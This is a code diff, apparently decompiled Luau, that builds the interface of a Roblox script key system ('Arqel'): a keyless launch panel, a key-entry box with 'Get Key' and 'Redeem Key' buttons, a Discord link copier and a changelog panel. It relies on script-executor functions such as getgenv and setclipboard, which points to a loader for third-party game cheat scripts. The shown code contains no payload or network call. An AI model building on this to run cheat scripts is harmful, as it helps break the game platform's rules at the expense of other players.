+	Frame.BackgroundTransparency = 1
+	Frame.Parent = gui
+
+	local Frame2 = Instance.new("Frame")
+
+	Frame2.Name = "MainFrame"
+	Frame2.Size = UDim2.new(0, p45, 0, p46)
+	Frame2.Position = UDim2.new(0.5, 0, 0, 0)
+	Frame2.AnchorPoint = Vector2.new(0.5, 0)
+	Frame2.BackgroundColor3 = arqel.Theme.Background
+	Frame2.BorderSizePixel = 0
+	Frame2.Parent = Frame
+	Instance.new("UICorner", Frame2).CornerRadius = UDim.new(0, 4)
+
+	local UIStroke = Instance.new("UIStroke", Frame2)
+
+	UIStroke.Color = arqel.Theme.Accent
+	UIStroke.Thickness = 2
+	UIStroke.Transparency = 0.4
+
+	local _, v293, v294, v295 = v225(Frame, p45, p47, p48, Frame2, p50, false)
+	local _, v297, v298, v299 = v200(Frame, p45, p47, p49, Frame2, p50)
+
+	local function v300()
+		local v301 = p45
+
+		if v294() then
+			v301 = v301 + p50 + v295
+		end
+
+		if v298() then
+			v301 = v301 + p50 + v299
+		end
+
+		return v301
+	end
+	local function v302(p52)
+		local v303 = v300()
+
+		if v294() then
+			v293(p52, Frame, v303 - p50 - v295)
+		else
+			v293(p52, Frame, v303)
+		end
+	end
+	local function v304(p53)
+		local v305 = v300()
+
+		if v298() then
+			v297(p53, Frame, v305 - p50 - v299)
+		else
+			v297(p53, Frame, v305)
+		end
+	end
+
+	return {
+		container = Frame,
+		mainFrame = Frame2,
+		mainStroke = UIStroke,
+		toggleUser = v302,
+		toggleCL = v304,
+		isUserOpen = v294,
+		isChangelogOpen = v298,
+		closeAllPanels = function(p54, p55, p56)
+			if v298() then
+				v304(p55)
+				task.wait(0.35)
+			end
+
+			if v294() then
+				v302(p54)
+				task.wait(0.35)
+			end
+
+			if p56 then
+				p56()
+			end
+		end
+	}
+end
+local function v306()
+	local ArqelKeylessSystem = v10:FindFirstChild("ArqelKeylessSystem")
+
+	if ArqelKeylessSystem then
+		ArqelKeylessSystem:Destroy()
+	end
+
+	local ArqelKeySystem = v10:FindFirstChild("ArqelKeySystem")
+
+	if ArqelKeySystem then
+		ArqelKeySystem:Destroy()
+	end
+
+	v72()
+
+	local v309 = v16()
+	local ScreenGui = Instance.new("ScreenGui")
+
+	ScreenGui.Name = "ArqelKeylessSystem"
+	ScreenGui.ResetOnSpawn = false
+	ScreenGui.IgnoreGuiInset = true
+	ScreenGui.Parent = v10
+
+	local v311 = v287(300, 265, 265, 165, 200, 12, {
+		gui = ScreenGui
+	})
+	local container = v311.container
+	local mainFrame = v311.mainFrame
+	local mainStroke = v311.mainStroke
+	local Frame = Instance.new("Frame")
+
+	Frame.Size = UDim2.new(1, 0, 0, 50)
+	Frame.BackgroundColor3 = arqel.Theme.Header
+	Frame.BorderSizePixel = 0
+	Frame.Active = true
+	Frame.Parent = mainFrame
+	Instance.new("UICorner", Frame).CornerRadius = UDim.new(0, 4)
+
+	local Frame2 = Instance.new("Frame")
+
+	Frame2.Size = UDim2.new(1, 0, 0, 8)
+	Frame2.Position = UDim2.new(0, 0, 1, -8)
+	Frame2.BackgroundColor3 = arqel.Theme.Header
+	Frame2.BorderSizePixel = 0
+	Frame2.Parent = Frame
+
+	local Frame3 = Instance.new("Frame")
+
+	Frame3.Size = UDim2.new(1, 0, 0, 1)
+	Frame3.Position = UDim2.new(0, 0, 1, 0)
+	Frame3.BackgroundColor3 = arqel.Theme.Accent
+	Frame3.BackgroundTransparency = 0.6
+	Frame3.BorderSizePixel = 0
+	Frame3.Parent = Frame
+
+	local ImageLabel = Instance.new("ImageLabel")
+
+	ImageLabel.Size = UDim2.new(0, 30, 0, 30)
+	ImageLabel.Position = UDim2.new(0, 14, 0.5, 0)
+	ImageLabel.AnchorPoint = Vector2.new(0, 0.5)
+	ImageLabel.BackgroundTransparency = 1
+	ImageLabel.Image = v42()
+	ImageLabel.ImageColor3 = arqel.Theme.Text
+	ImageLabel.ScaleType = Enum.ScaleType.Fit
+	ImageLabel.Parent = Frame
+
+	local TextLabel = Instance.new("TextLabel")
+
+	TextLabel.Size = UDim2.new(1, -90, 1, 0)
+	TextLabel.Position = UDim2.new(0, 54, 0, 0)
+	TextLabel.BackgroundTransparency = 1
+	TextLabel.Text = arqel.Appearance.Title
+	TextLabel.TextColor3 = arqel.Theme.Text
+	TextLabel.TextSize = v309 and 24 or 26
+	TextLabel.Font = Enum.Font.ArimoBold
+	TextLabel.TextXAlignment = Enum.TextXAlignment.Left
+	TextLabel.Parent = Frame
+
+	local ImageButton = Instance.new("ImageButton")
+
+	ImageButton.Size = UDim2.new(0, 22, 0, 22)
+	ImageButton.Position = UDim2.new(1, -14, 0.5, 0)
+	ImageButton.AnchorPoint = Vector2.new(1, 0.5)
+	ImageButton.BackgroundTransparency = 1
+	ImageButton.Image = v41("close")
+	ImageButton.ImageColor3 = arqel.Theme.TextDim
+	ImageButton.ScaleType = Enum.ScaleType.Fit
+	ImageButton.Parent = Frame
+	ImageButton.MouseEnter:Connect(function()
+		v3:Create(ImageButton, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.Error
+		}):Play()
+	end)
+	ImageButton.MouseLeave:Connect(function()
+		v3:Create(ImageButton, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.TextDim
+		}):Play()
+	end)
+
+	local Frame4 = Instance.new("Frame")
+
+	Frame4.Size = UDim2.new(0.94, 0, 0, 52)
+	Frame4.Position = UDim2.new(0.5, 0, 0, 60)
+	Frame4.AnchorPoint = Vector2.new(0.5, 0)
+	Frame4.BackgroundColor3 = arqel.Theme.Success
+	Frame4.BackgroundTransparency = 0.85
+	Frame4.BorderSizePixel = 0
+	Frame4.Parent = mainFrame
+	Instance.new("UICorner", Frame4).CornerRadius = UDim.new(0, 4)
+
+	local UIStroke = Instance.new("UIStroke", Frame4)
+
+	UIStroke.Color = arqel.Theme.Success
+	UIStroke.Thickness = 1
+	UIStroke.Transparency = 0.5
+
+	local ImageLabel2 = Instance.new("ImageLabel")
+
+	ImageLabel2.Size = UDim2.new(0, 24, 0, 24)
+	ImageLabel2.Position = UDim2.new(0, 16, 0.5, 0)
+	ImageLabel2.AnchorPoint = Vector2.new(0, 0.5)
+	ImageLabel2.BackgroundTransparency = 1
+	ImageLabel2.Image = v41("check")
+	ImageLabel2.ImageColor3 = arqel.Theme.Success
+	ImageLabel2.ScaleType = Enum.ScaleType.Fit
+	ImageLabel2.Parent = Frame4
+
+	local TextLabel2 = Instance.new("TextLabel")
+
+	TextLabel2.Size = UDim2.new(1, -60, 1, 0)
+	TextLabel2.Position = UDim2.new(0, 52, 0, 0)
+	TextLabel2.BackgroundTransparency = 1
+	TextLabel2.Text = "Access Granted"
+	TextLabel2.TextColor3 = arqel.Theme.Success
+	TextLabel2.TextSize = v309 and 17 or 18
+	TextLabel2.Font = Enum.Font.ArimoBold
+	TextLabel2.TextXAlignment = Enum.TextXAlignment.Left
+	TextLabel2.Parent = Frame4
+
+	local TextLabel3 = Instance.new("TextLabel")
+
+	TextLabel3.Size = UDim2.new(1, 0, 0, 20)
+	TextLabel3.Position = UDim2.new(0.5, 0, 0, 120)
+	TextLabel3.AnchorPoint = Vector2.new(0.5, 0)
+	TextLabel3.BackgroundTransparency = 1
+	TextLabel3.Text = "Keyless Script"
+	TextLabel3.TextColor3 = arqel.Theme.TextDim
+	TextLabel3.TextSize = v309 and 14 or 15
+	TextLabel3.Font = Enum.Font.ArimoBold
+	TextLabel3.Parent = mainFrame
+
+	local Frame5 = Instance.new("Frame")
+
+	Frame5.Size = UDim2.new(1, 0, 0, 3)
+	Frame5.Position = UDim2.new(0, 0, 0, 148)
+	Frame5.BackgroundColor3 = arqel.Theme.Divider
+	Frame5.BorderSizePixel = 0
+	Frame5.Parent = mainFrame
+
+	local TextButton = Instance.new("TextButton")
+
+	TextButton.Size = UDim2.new(0.75, 0, 0, 42)
+	TextButton.Position = UDim2.new(0.5, 0, 0, 163)
+	TextButton.AnchorPoint = Vector2.new(0.5, 0)
+	TextButton.BackgroundColor3 = arqel.Theme.Accent
+	TextButton.BorderSizePixel = 0
+	TextButton.Text = ""
+	TextButton.AutoButtonColor = false
+	TextButton.Parent = mainFrame
+	Instance.new("UICorner", TextButton).CornerRadius = UDim.new(0, 4)
+
+	local UIStroke2 = Instance.new("UIStroke", TextButton)
+
+	UIStroke2.Color = arqel.Theme.AccentHover
+	UIStroke2.Thickness = 1
+	UIStroke2.Transparency = 0.5
+
+	local Frame6 = Instance.new("Frame")
+
+	Frame6.Size = UDim2.new(1, 0, 1, 0)
+	Frame6.BackgroundTransparency = 1
+	Frame6.Parent = TextButton
+
+	local UIListLayout = Instance.new("UIListLayout", Frame6)
+
+	UIListLayout.FillDirection = Enum.FillDirection.Horizontal
+	UIListLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+	UIListLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+	UIListLayout.Padding = UDim.new(0, 8)
+
+	local ImageLabel3 = Instance.new("ImageLabel")
+
+	ImageLabel3.Size = UDim2.new(0, 18, 0, 18)
+	ImageLabel3.BackgroundTransparency = 1
+	ImageLabel3.Image = v41("shield")
+	ImageLabel3.ImageColor3 = arqel.Theme.Text
+	ImageLabel3.ScaleType = Enum.ScaleType.Fit
+	ImageLabel3.LayoutOrder = 1
+	ImageLabel3.Parent = Frame6
+
+	local TextLabel4 = Instance.new("TextLabel")
+
+	TextLabel4.Size = UDim2.new(0, 0, 0, 18)
+	TextLabel4.AutomaticSize = Enum.AutomaticSize.X
+	TextLabel4.BackgroundTransparency = 1
+	TextLabel4.Text = "Launch Script"
+	TextLabel4.TextColor3 = arqel.Theme.Text
+	TextLabel4.TextSize = v309 and 14 or 15
+	TextLabel4.Font = Enum.Font.ArimoBold
+	TextLabel4.LayoutOrder = 2
+	TextLabel4.Parent = Frame6
+	TextButton.MouseEnter:Connect(function()
+		v3:Create(TextButton, TweenInfo.new(0.15), {
+			BackgroundColor3 = arqel.Theme.AccentHover
+		}):Play()
+	end)
+	TextButton.MouseLeave:Connect(function()
+		v3:Create(TextButton, TweenInfo.new(0.15), {
+			BackgroundColor3 = arqel.Theme.Accent
+		}):Play()
+	end)
+
+	local TextButton2 = Instance.new("TextButton")
+
+	TextButton2.Size = UDim2.new(0, 36, 0, 36)
+	TextButton2.Position = UDim2.new(0.5, -44, 0, 213)
+	TextButton2.AnchorPoint = Vector2.new(0.5, 0)
+	TextButton2.BackgroundColor3 = arqel.Theme.Background
+	TextButton2.BorderSizePixel = 0
+	TextButton2.Text = ""
+	TextButton2.AutoButtonColor = false
+	TextButton2.Parent = mainFrame
+	Instance.new("UICorner", TextButton2).CornerRadius = UDim.new(0, 4)
+
+	local ImageLabel4 = Instance.new("ImageLabel")
+
+	ImageLabel4.Size = UDim2.new(0, 18, 0, 18)
+	ImageLabel4.Position = UDim2.new(0.5, 0, 0.5, 0)
+	ImageLabel4.AnchorPoint = Vector2.new(0.5, 0.5)
+	ImageLabel4.BackgroundTransparency = 1
+	ImageLabel4.Image = v41("user")
+	ImageLabel4.ImageColor3 = arqel.Theme.TextDim
+	ImageLabel4.ScaleType = Enum.ScaleType.Fit
+	ImageLabel4.Parent = TextButton2
+	TextButton2.MouseEnter:Connect(function()
+		v3:Create(ImageLabel4, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.Accent
+		}):Play()
+	end)
+	TextButton2.MouseLeave:Connect(function()
+		v3:Create(ImageLabel4, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.TextDim
+		}):Play()
+	end)
+
+	local TextButton3 = Instance.new("TextButton")
+
+	TextButton3.Size = UDim2.new(0, 36, 0, 36)
+	TextButton3.Position = UDim2.new(0.5, 0, 0, 213)
+	TextButton3.AnchorPoint = Vector2.new(0.5, 0)
+	TextButton3.BackgroundColor3 = arqel.Theme.Background
+	TextButton3.BorderSizePixel = 0
+	TextButton3.Text = ""
+	TextButton3.AutoButtonColor = false
+	TextButton3.Parent = mainFrame
+	Instance.new("UICorner", TextButton3).CornerRadius = UDim.new(0, 4)
+
+	local ImageLabel5 = Instance.new("ImageLabel")
+
+	ImageLabel5.Size = UDim2.new(0, 18, 0, 18)
+	ImageLabel5.Position = UDim2.new(0.5, 0, 0.5, 0)
+	ImageLabel5.AnchorPoint = Vector2.new(0.5, 0.5)
+	ImageLabel5.BackgroundTransparency = 1
+	ImageLabel5.Image = v41("discord")
+	ImageLabel5.ImageColor3 = arqel.Theme.Discord
+	ImageLabel5.ScaleType = Enum.ScaleType.Fit
+	ImageLabel5.Parent = TextButton3
+	TextButton3.MouseEnter:Connect(function()
+		v3:Create(ImageLabel5, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.DiscordHover
+		}):Play()
+	end)
+	TextButton3.MouseLeave:Connect(function()
+		v3:Create(ImageLabel5, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.Discord
+		}):Play()
+	end)
+
+	local TextButton4 = Instance.new("TextButton")
+
+	TextButton4.Size = UDim2.new(0, 36, 0, 36)
+	TextButton4.Position = UDim2.new(0.5, 44, 0, 213)
+	TextButton4.AnchorPoint = Vector2.new(0.5, 0)
+	TextButton4.BackgroundColor3 = arqel.Theme.Background
+	TextButton4.BorderSizePixel = 0
+	TextButton4.Text = ""
+	TextButton4.AutoButtonColor = false
+	TextButton4.Parent = mainFrame
+	Instance.new("UICorner", TextButton4).CornerRadius = UDim.new(0, 4)
+
+	local ImageLabel6 = Instance.new("ImageLabel")
+
+	ImageLabel6.Size = UDim2.new(0, 18, 0, 18)
+	ImageLabel6.Position = UDim2.new(0.5, 0, 0.5, 0)
+	ImageLabel6.AnchorPoint = Vector2.new(0.5, 0.5)
+	ImageLabel6.BackgroundTransparency = 1
+	ImageLabel6.Image = v41("changelog")
+	ImageLabel6.ImageColor3 = arqel.Theme.TextDim
+	ImageLabel6.ScaleType = Enum.ScaleType.Fit
+	ImageLabel6.Parent = TextButton4
+	TextButton4.MouseEnter:Connect(function()
+		v3:Create(ImageLabel6, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.Text
+		}):Play()
+	end)
+	TextButton4.MouseLeave:Connect(function()
+		v3:Create(ImageLabel6, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.TextDim
+		}):Play()
+	end)
+
+	if #arqel.Changelog == 0 then
+		TextButton4.Visible = false
+		TextButton2.Position = UDim2.new(0.5, -22, 0, 213)
+		TextButton3.Position = UDim2.new(0.5, 22, 0, 213)
+	end
+
+	local v339 = v92(mainFrame, 300, 265)
+
+	TextButton2.MouseButton1Click:Connect(function()
+		v311.toggleUser(ImageLabel4)
+	end)
+	TextButton4.MouseButton1Click:Connect(function()
+		v311.toggleCL(ImageLabel6)
+	end)
+
+	local function v340(p57)
+		v311.closeAllPanels(ImageLabel4, ImageLabel6, function()
+			v339.close(function()
+				task.wait(0.3)
+
+				if p57 then
+					p57()
+				end
+			end)
+		end)
+	end
+
+	ImageButton.MouseButton1Click:Connect(function()
+		arqel:Notify("Goodbye", "See you next time!", 2, "close")
+		v340(function()
+			v76()
+			v3:Create(container, TweenInfo.new(0.4, Enum.EasingStyle.Quart), {
+				Position = UDim2.new(0.5, 0, -0.5, 0)
+			}):Play()
+			v3:Create(mainFrame, TweenInfo.new(0.3), {
+				BackgroundTransparency = 1
+			}):Play()
+			v3:Create(mainStroke, TweenInfo.new(0.3), {
+				Transparency = 1
+			}):Play()
+			task.wait(0.4)
+			ScreenGui:Destroy()
+		end)
+
+		if arqel.Callbacks.OnClose then
+			arqel.Callbacks.OnClose()
+		end
+	end)
+	TextButton.MouseButton1Click:Connect(function()
+		arqel:Notify("Launching", "Script loaded successfully!", 2, "success")
+		getgenv().SCRIPT_KEY = "KEYLESS"
+		getgenv().ArqelLoaded = false
+		v340(function()
+			v74()
+			v3:Create(container, TweenInfo.new(0.4, Enum.EasingStyle.Quart), {
+				Position = UDim2.new(0.5, 0, -0.5, 0)
+			}):Play()
+			v3:Create(mainFrame, TweenInfo.new(0.3), {
+				BackgroundTransparency = 1
+			}):Play()
+			v3:Create(mainStroke, TweenInfo.new(0.3), {
+				Transparency = 1
+			}):Play()
+			task.wait(0.4)
+			ScreenGui:Destroy()
+
+			if not t1.IsJunkieMode and arqel.Callbacks.OnSuccess then
+				arqel.Callbacks.OnSuccess()
+			end
+		end)
+	end)
+	TextButton3.MouseButton1Click:Connect(function()
+		if arqel.Links.Discord ~= "" then
+			arqel:Notify("Discord", "Invite link copied!", 2, "discord")
+			pcall(function()
+				setclipboard(arqel.Links.Discord)
+			end)
+		end
+	end)
+	v80(Frame, container)
+	v3:Create(container, TweenInfo.new(0.5, Enum.EasingStyle.Quart), {
+		Position = UDim2.new(0.5, 0, 0.45, 0)
+	}):Play()
+	task.wait(0.6)
+	v339.open(function()
+		ImageLabel2.Size = UDim2.new(0, 0, 0, 0)
+		v3:Create(ImageLabel2, TweenInfo.new(0.4, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {
+			Size = UDim2.new(0, 24, 0, 24)
+		}):Play()
+		task.wait(0.2)
+		v311.toggleUser(ImageLabel4)
+
+		if #arqel.Changelog > 0 then
+			task.wait(0.3)
+			v311.toggleCL(ImageLabel6)
+		end
+	end)
+end
+local function v341()
+	local ArqelKeySystem = v10:FindFirstChild("ArqelKeySystem")
+
+	if ArqelKeySystem then
+		ArqelKeySystem:Destroy()
+	end
+
+	local ArqelKeylessSystem = v10:FindFirstChild("ArqelKeylessSystem")
+
+	if ArqelKeylessSystem then
+		ArqelKeylessSystem:Destroy()
+	end
+
+	v72()
+
+	local v344 = v16()
+	local v345 = v17()
+	local v346 = v45()
+	local v347 = v346 and 53 or 0
+	local v348 = v344 and math.clamp(360 * v345, 320, 400) or 360
+	local v349 = v344 and math.clamp(400 * v345, 320, 440) or 400
+	local v350 = v348 + v347
+	local v351 = v344 and math.clamp(56 * v345, 48, 62) or 56
+	local v352 = v344 and math.clamp(42 * v345, 38, 48) or 42
+	local v353 = v344 and math.clamp(60 * v345, 52, 68) or 60
+	local ScreenGui = Instance.new("ScreenGui")
+
+	ScreenGui.Name = "ArqelKeySystem"
+	ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+	ScreenGui.ResetOnSpawn = false
+	ScreenGui.IgnoreGuiInset = true
+	ScreenGui.Parent = v10
+
+	local v355 = v287(v349, v350, v348, 180, 220, 12, {
+		gui = ScreenGui
+	})
+	local container = v355.container
+	local mainFrame = v355.mainFrame
+	local Frame = Instance.new("Frame")
+
+	Frame.Size = UDim2.new(1, 0, 0, 50)
+	Frame.BackgroundColor3 = arqel.Theme.Header
+	Frame.BorderSizePixel = 0
+	Frame.Active = true
+	Frame.Parent = mainFrame
+	Instance.new("UICorner", Frame).CornerRadius = UDim.new(0, 4)
+
+	local Frame2 = Instance.new("Frame")
+
+	Frame2.Size = UDim2.new(1, 0, 0, 6)
+	Frame2.Position = UDim2.new(0, 0, 1, -6)
+	Frame2.BackgroundColor3 = arqel.Theme.Header
+	Frame2.BorderSizePixel = 0
+	Frame2.Parent = Frame
+
+	local Frame3 = Instance.new("Frame")
+
+	Frame3.Size = UDim2.new(1, 0, 0, 1)
+	Frame3.Position = UDim2.new(0, 0, 1, 0)
+	Frame3.BackgroundColor3 = arqel.Theme.Accent
+	Frame3.BackgroundTransparency = 0.6
+	Frame3.BorderSizePixel = 0
+	Frame3.Parent = Frame
+
+	local ImageLabel = Instance.new("ImageLabel")
+
+	ImageLabel.Size = arqel.Appearance.IconSize
+	ImageLabel.Position = UDim2.new(0, 14, 0.5, 0)
+	ImageLabel.AnchorPoint = Vector2.new(0, 0.5)
+	ImageLabel.BackgroundTransparency = 1
+	ImageLabel.Image = v42()
+	ImageLabel.ImageColor3 = arqel.Theme.Text
+	ImageLabel.ScaleType = Enum.ScaleType.Fit
+	ImageLabel.Parent = Frame
+
+	local TextLabel = Instance.new("TextLabel")
+
+	TextLabel.Size = UDim2.new(1, -90, 1, 0)
+	TextLabel.Position = UDim2.new(0, 14 + arqel.Appearance.IconSize.X.Offset + 10, 0, 0)
+	TextLabel.BackgroundTransparency = 1
+	TextLabel.Text = arqel.Appearance.Title
+	TextLabel.TextColor3 = arqel.Theme.Text
+	TextLabel.TextSize = v344 and 24 or 26
+	TextLabel.Font = Enum.Font.ArimoBold
+	TextLabel.TextXAlignment = Enum.TextXAlignment.Left
+	TextLabel.Parent = Frame
+
+	local ImageButton = Instance.new("ImageButton")
+
+	ImageButton.Size = UDim2.new(0, 22, 0, 22)
+	ImageButton.Position = UDim2.new(1, -14, 0.5, 0)
+	ImageButton.AnchorPoint = Vector2.new(1, 0.5)
+	ImageButton.BackgroundTransparency = 1
+	ImageButton.Image = v41("close")
+	ImageButton.ImageColor3 = arqel.Theme.TextDim
+	ImageButton.ScaleType = Enum.ScaleType.Fit
+	ImageButton.Parent = Frame
+	ImageButton.MouseEnter:Connect(function()
+		v3:Create(ImageButton, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.Error
+		}):Play()
+	end)
+	ImageButton.MouseLeave:Connect(function()
+		v3:Create(ImageButton, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.TextDim
+		}):Play()
+	end)
+
+	local Frame4 = Instance.new("Frame")
+
+	Frame4.Size = UDim2.new(0.94, 0, 0, v353)
+	Frame4.Position = UDim2.new(0.5, 0, 0, 60)
+	Frame4.AnchorPoint = Vector2.new(0.5, 0)
+	Frame4.BackgroundColor3 = arqel.Theme.Input
+	Frame4.BorderSizePixel = 0
+	Frame4.ClipsDescendants = true
+	Frame4.Parent = mainFrame
+	Instance.new("UICorner", Frame4).CornerRadius = UDim.new(0, 4)
+
+	local UIStroke = Instance.new("UIStroke", Frame4)
+
+	UIStroke.Color = arqel.Theme.Accent
+	UIStroke.Thickness = 1
+	UIStroke.Transparency = 0.8
+
+	local ImageLabel2 = Instance.new("ImageLabel")
+
+	ImageLabel2.Size = UDim2.new(0, 24, 0, 24)
+	ImageLabel2.Position = UDim2.new(0, 16, 0.5, 0)
+	ImageLabel2.AnchorPoint = Vector2.new(0, 0.5)
+	ImageLabel2.BackgroundTransparency = 1
+	ImageLabel2.Image = v41("lock")
+	ImageLabel2.ImageColor3 = arqel.Theme.StatusIdle
+	ImageLabel2.ScaleType = Enum.ScaleType.Fit
+	ImageLabel2.Parent = Frame4
+
+	local TextLabel2 = Instance.new("TextLabel")
+
+	TextLabel2.Size = UDim2.new(1, -60, 1, 0)
+	TextLabel2.Position = UDim2.new(0, 52, 0, 0)
+	TextLabel2.BackgroundTransparency = 1
+	TextLabel2.Text = arqel.Appearance.Subtitle
+	TextLabel2.TextColor3 = arqel.Theme.StatusIdle
+	TextLabel2.TextSize = v344 and 17 or 18
+	TextLabel2.Font = Enum.Font.ArimoBold
+	TextLabel2.TextXAlignment = Enum.TextXAlignment.Left
+	TextLabel2.TextTruncate = Enum.TextTruncate.AtEnd
+	TextLabel2.Parent = Frame4
+
+	local v368 = 60 + v353 + 10
+	local Frame5 = Instance.new("Frame")
+
+	Frame5.Size = UDim2.new(0.94, 0, 0, v351)
+	Frame5.Position = UDim2.new(0.5, 0, 0, v368)
+	Frame5.AnchorPoint = Vector2.new(0.5, 0)
+	Frame5.BackgroundColor3 = arqel.Theme.Input
+	Frame5.BorderSizePixel = 0
+	Frame5.ClipsDescendants = true
+	Frame5.Parent = mainFrame
+	Instance.new("UICorner", Frame5).CornerRadius = UDim.new(0, 4)
+
+	local UIStroke2 = Instance.new("UIStroke", Frame5)
+
+	UIStroke2.Color = arqel.Theme.Accent
+	UIStroke2.Thickness = 1
+	UIStroke2.Transparency = 0.7
+
+	local TextBox = Instance.new("TextBox")
+
+	TextBox.Size = UDim2.new(1, -24, 1, 0)
+	TextBox.Position = UDim2.new(0, 12, 0.5, 0)
+	TextBox.AnchorPoint = Vector2.new(0, 0.5)
+	TextBox.BackgroundTransparency = 1
+	TextBox.Text = ""
+	TextBox.TextColor3 = arqel.Theme.Text
+	TextBox.PlaceholderText = "Enter your key..."
+	TextBox.PlaceholderColor3 = arqel.Theme.TextDim
+	TextBox.TextSize = v344 and 17 or 18
+	TextBox.Font = Enum.Font.ArimoBold
+	TextBox.ClearTextOnFocus = false
+	TextBox.TextTruncate = Enum.TextTruncate.AtEnd
+	TextBox.TextXAlignment = Enum.TextXAlignment.Left
+	TextBox.Parent = Frame5
+	TextBox.Focused:Connect(function()
+		v3:Create(UIStroke2, TweenInfo.new(0.15), {
+			Transparency = 0.3
+		}):Play()
+	end)
+	TextBox.FocusLost:Connect(function()
+		v3:Create(UIStroke2, TweenInfo.new(0.15), {
+			Transparency = 0.7
+		}):Play()
+	end)
+
+	local v372 = v368 + v351 + 12
+	local Frame6 = Instance.new("Frame")
+
+	Frame6.Size = UDim2.new(1, 0, 0, 3)
+	Frame6.Position = UDim2.new(0, 0, 0, v372)
+	Frame6.BackgroundColor3 = arqel.Theme.Divider
+	Frame6.BorderSizePixel = 0
+	Frame6.Parent = mainFrame
+
+	local v374 = v372 + 15
+
+	local function createTextButton(p58, p59, p60, p61)
+		local TextButton = Instance.new("TextButton")
+
+		TextButton.Size = UDim2.new(0.75, 0, 0, v352)
+		TextButton.Position = UDim2.new(0.5, 0, 0, p61)
+		TextButton.AnchorPoint = Vector2.new(0.5, 0)
+		TextButton.BackgroundColor3 = p60 and arqel.Theme.Accent or arqel.Theme.Input
+		TextButton.BorderSizePixel = 0
+		TextButton.Text = ""
+		TextButton.AutoButtonColor = false
+		TextButton.Parent = mainFrame
+		Instance.new("UICorner", TextButton).CornerRadius = UDim.new(0, 4)
+
+		local UIStroke3 = Instance.new("UIStroke", TextButton)
+
+		UIStroke3.Color = p60 and arqel.Theme.AccentHover or arqel.Theme.Accent
+		UIStroke3.Thickness = 1
+		UIStroke3.Transparency = p60 and 0.5 or 0.7
+
+		local Frame7 = Instance.new("Frame")
+
+		Frame7.Size = UDim2.new(1, 0, 1, 0)
+		Frame7.BackgroundTransparency = 1
+		Frame7.Parent = TextButton
+
+		local UIListLayout = Instance.new("UIListLayout", Frame7)
+
+		UIListLayout.FillDirection = Enum.FillDirection.Horizontal
+		UIListLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+		UIListLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+		UIListLayout.Padding = UDim.new(0, 8)
+
+		local ImageLabel3 = Instance.new("ImageLabel")
+
+		ImageLabel3.Size = UDim2.new(0, 18, 0, 18)
+		ImageLabel3.BackgroundTransparency = 1
+		ImageLabel3.Image = v41(p59)
+		ImageLabel3.ImageColor3 = arqel.Theme.Text
+		ImageLabel3.ScaleType = Enum.ScaleType.Fit
+		ImageLabel3.LayoutOrder = 1
+		ImageLabel3.Parent = Frame7
+
+		local TextLabel3 = Instance.new("TextLabel")
+
+		TextLabel3.Size = UDim2.new(0, 0, 0, 20)
+		TextLabel3.AutomaticSize = Enum.AutomaticSize.X
+		TextLabel3.BackgroundTransparency = 1
+		TextLabel3.Text = p58
+		TextLabel3.TextColor3 = arqel.Theme.Text
+		TextLabel3.TextSize = v344 and 14 or 15
+		TextLabel3.Font = Enum.Font.ArimoBold
+		TextLabel3.LayoutOrder = 2
+		TextLabel3.Parent = Frame7
+
+		local BackgroundColor3 = TextButton.BackgroundColor3
+		local AccentHover = p60 and arqel.Theme.AccentHover or arqel.Theme.Accent
+
+		TextButton.MouseEnter:Connect(function()
+			local t21 = {
+				BackgroundColor3 = AccentHover
+			}
+
+			v3:Create(TextButton, TweenInfo.new(0.15), t21):Play()
+		end)
+		TextButton.MouseLeave:Connect(function()
+			local t22 = {
+				BackgroundColor3 = BackgroundColor3
+			}
+
+			v3:Create(TextButton, TweenInfo.new(0.15), t22):Play()
+		end)
+
+		return TextButton
+	end
+
+	local getKey = createTextButton("Get Key", "key", false, v374)
+	local redeemKey = createTextButton("Redeem Key", "shield", true, v374 + v352 + 5)
+	local v388 = v374 + v352 * 2 + 10
+	local TextButton = Instance.new("TextButton")
+
+	TextButton.Size = UDim2.new(0, 36, 0, 36)
+	TextButton.Position = UDim2.new(0.5, -44, 0, v388)
+	TextButton.AnchorPoint = Vector2.new(0.5, 0)
+	TextButton.BackgroundColor3 = arqel.Theme.Background
+	TextButton.BorderSizePixel = 0
+	TextButton.Text = ""
+	TextButton.AutoButtonColor = false
+	TextButton.Parent = mainFrame
+	Instance.new("UICorner", TextButton).CornerRadius = UDim.new(0, 4)
+
+	local ImageLabel3 = Instance.new("ImageLabel")
+
+	ImageLabel3.Size = UDim2.new(0, 18, 0, 18)
+	ImageLabel3.Position = UDim2.new(0.5, 0, 0.5, 0)
+	ImageLabel3.AnchorPoint = Vector2.new(0.5, 0.5)
+	ImageLabel3.BackgroundTransparency = 1
+	ImageLabel3.Image = v41("user")
+	ImageLabel3.ImageColor3 = arqel.Theme.TextDim
+	ImageLabel3.ScaleType = Enum.ScaleType.Fit
+	ImageLabel3.Parent = TextButton
+	TextButton.MouseEnter:Connect(function()
+		v3:Create(ImageLabel3, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.Accent
+		}):Play()
+	end)
+	TextButton.MouseLeave:Connect(function()
+		v3:Create(ImageLabel3, TweenInfo.new(0.15), {
+			ImageColor3 = arqel.Theme.TextDim
+		}):Play()
+	end)
+
+	local TextButton2 = Instance.new("TextButton")
+
+	TextButton2.Size = UDim2.new(0, 36, 0, 36)
+	TextButton2.Position = UDim2.new(0.5, 0, 0, v388)
+	TextButton2.AnchorPoint = Vector2.new(0.5, 0)
+	TextButton2.BackgroundColor3 = arqel.Theme.Background
+	TextButton2.BorderSizePixel = 0
+	TextButton2.Text = ""
+	TextButton2.AutoButtonColor = false
+	TextButton2.Parent = mainFrame
